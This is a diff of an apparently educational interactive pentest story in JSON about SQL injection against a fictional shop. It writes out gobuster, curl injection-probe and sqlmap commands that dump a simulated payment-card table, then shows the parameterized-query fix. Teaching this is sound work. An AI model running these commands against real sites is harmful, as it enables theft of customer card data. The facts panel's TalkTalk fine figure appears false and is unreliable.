@@ -42,7 +42,7 @@
             { "type": "narration", "text": "You start with directory busting. The site has more hidden pages than the sitemap shows." }
           ],
           "terminal": [
-            { "cmd": "gobuster dir -u https://shopzone.com -w /usr/share/wordlists/dirb/common.txt", "delay": 900, "output": "/admin        (Status: 200)\n/api          (Status: 200)\n/backup       (Status: 403)\n/products     (Status: 200)\n/search       (Status: 200)  ← injectable?\n/user/profile (Status: 200)" },
+            { "cmd": "gobuster dir -u https://shopzone.com -w /usr/share/wordlists/dirb/common.txt", "delay": 900, "output": "/admin        (Status: 200)\n/api          (Status: 200)\n/backup       (Status: 403)\n/products     (Status: 200)\n/search       (Status: 200)  <- injectable?\n/user/profile (Status: 200)" },
             { "cmd": "curl -s 'https://shopzone.com/products?id=1'", "delay": 400, "output": "HTTP 200 OK\n{\"id\":1,\"name\":\"Laptop Stand\",\"price\":29.99}" }
           ],
           "panels_after": [
@@ -69,10 +69,10 @@
             { "type": "narration", "text": "You pass a single quote to the product ID. The server returns a database error. The application is vulnerable." }
           ],
           "terminal": [
-            { "cmd": "curl 'https://shopzone.com/products?id=1\''" , "delay": 400, "output": "ERROR 1064 (42000): You have an error in your SQL syntax near \"'1'' at line 1\n[!] SQL error exposed — unparameterized query confirmed" },
+            { "cmd": "curl 'https://shopzone.com/products?id=1%27'", "delay": 400, "output": "ERROR 1064 (42000): You have an error in your SQL syntax near \"'1'\" at line 1\n[!] SQL error exposed — unparameterized query confirmed" },
             { "cmd": "sqlmap -u 'https://shopzone.com/products?id=1' --dbs --batch --level=3", "delay": 1800, "output": "[INFO] GET parameter 'id' is injectable\n[INFO] injection type: UNION query\n\nAvailable databases:\n  [*] information_schema\n  [*] shopzone_prod\n  [*] shopzone_analytics" },
             { "cmd": "sqlmap -u 'https://shopzone.com/products?id=1' -D shopzone_prod --tables", "delay": 1200, "output": "Tables in shopzone_prod:\n  customers (120,847 rows)\n  orders\n  payment_cards\n  admin_users" },
-            { "cmd": "sqlmap -u 'https://shopzone.com/products?id=1' -D shopzone_prod -T payment_cards --dump --batch", "delay": 2000, "output": "[!!!] Dumping payment_cards table...\n\n| id | card_number      | cvv | expiry | holder          |\n|----|-----------------|-----|--------|-----------------|\n|  1 | 4532-xxxx-xxxx-1234 | *** | 12/26 | John Smith      |\n|  2 | 5200-xxxx-xxxx-5678 | *** | 08/25 | Sarah Johnson   |\n  ...\n[+] 120,847 records accessible" }
+            { "cmd": "sqlmap -u 'https://shopzone.com/products?id=1' -D shopzone_prod -T payment_cards --dump --batch", "delay": 2000, "output": "[!!!] Dumping payment_cards table...\n\n| id | card_number         | cvv | expiry | holder        |\n|----|---------------------|-----|--------|---------------|\n|  1 | 4532-xxxx-xxxx-1234 | *** | 12/26  | John Smith    |\n|  2 | 5200-xxxx-xxxx-5678 | *** | 08/25  | Sarah Johnson |\n  ...\n[+] 120,847 records accessible" }
           ],
           "panels_after": [
             { "type": "narration", "text": "120,847 payment cards. In a pentest context you stop here and document. In a real attack, this is a $50M data breach." },
@@ -122,7 +122,7 @@
             { "type": "dialogue", "speaker": "YOU", "text": "Probably since launch. The fix is one line: parameterized queries. Every query. No exceptions." }
           ],
           "terminal": [
-            { "cmd": "# Vulnerable code", "delay": 200, "output": "# BEFORE (vulnerable):\n  query = \"SELECT * FROM products WHERE id = \" + request.args['id']\n\n# AFTER (secure):\n  query = \"SELECT * FROM products WHERE id = ?\"\n  cursor.execute(query, (request.args['id'],))" }
+            { "cmd": "# Vulnerable vs secure code comparison", "delay": 200, "output": "# BEFORE (vulnerable):\n  query = \"SELECT * FROM products WHERE id = \" + request.args['id']\n\n# AFTER (secure — parameterized):\n  query = \"SELECT * FROM products WHERE id = ?\"\n  cursor.execute(query, (request.args['id'],))" }
           ],
           "choices": [
             { "text": "[ MISSION COMPLETE — VIEW DEBRIEF ]", "next": "__end__", "score": 500 }
@@ -152,7 +152,7 @@
           "SQL injection is #3 in OWASP Top 10 2023",
           "Average cost of a web breach: $4.45M (IBM 2023)",
           "Heartland Payment Systems breach: 130M cards via SQLi",
-          "TalkTalk breach: 157,000 customers, £77M fine, SQLi root cause"
+          "TalkTalk breach: 157,000 customers, 77M GBP fine, SQLi root cause"
         ]
       },
       {
